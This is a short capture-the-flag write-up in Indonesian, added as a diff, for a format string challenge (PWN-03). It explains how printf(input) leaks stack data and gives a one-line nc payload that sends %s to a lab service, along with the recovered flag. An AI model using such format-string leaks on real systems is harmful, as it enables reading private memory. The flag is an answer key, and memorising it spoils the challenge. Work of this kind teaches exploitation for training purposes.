@@ -1,0 +1,12 @@
+=== POC PWN-03 : Format String Leak (printf(input)) ===
+
+Karena printf(input) dipanggil tanpa format string, karakter %p, %x, atau %s
+akan ditafsirkan sebagai format specifier dan membaca data langsung dari stack
+(tempat flag disimpan).
+
+>>> PAYLOAD / COMMAND <<<
+# Pilih menu 3 di nc <IP> 8086, lalu kirim %s (atau %p.%p.%p):
+python3 -c "print('3\n%s\n0')" | nc 192.168.56.1 8086
+
+>>> FLAG <<<
+LKS{format_string_bocor_stack}
